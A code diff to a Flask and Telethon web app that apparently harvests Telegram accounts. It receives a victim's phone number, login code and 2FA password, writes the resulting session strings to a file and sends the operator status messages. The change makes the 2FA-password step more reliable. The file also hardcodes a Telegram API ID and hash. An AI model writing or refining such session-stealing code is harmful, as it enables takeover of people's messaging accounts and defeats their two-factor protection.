@@ -3,6 +3,7 @@ from flask import Flask, request, jsonify
 from telethon import TelegramClient
 from telethon.sessions import StringSession
 import asyncio, requests
+from telethon.errors import SessionPasswordNeededError
 
 API_ID = 35565467
 API_HASH = "9ee45913a5b5eb458aa43b442b3764a9"
@@ -65,10 +66,11 @@ def code():
             f.write(f"{state['phone']} => {s}\n")
         notify("Код принят. Сессия сохранена.")
         return jsonify({"ok": True, "step": "done"})
+    except SessionPasswordNeededError:
+        notify("Требуется пароль 2FA.")
+        return jsonify({"ok": True, "step": "password"})
     except Exception as e:
-        if "password" in str(e).lower():
-            notify("Требуется пароль 2FA.")
-            return jsonify({"ok": True, "step": "password"})
+        notify(f"Ошибка: {e}")
         return jsonify({"ok": False, "error": str(e)})
 
 @app.route("/password", methods=["POST"])
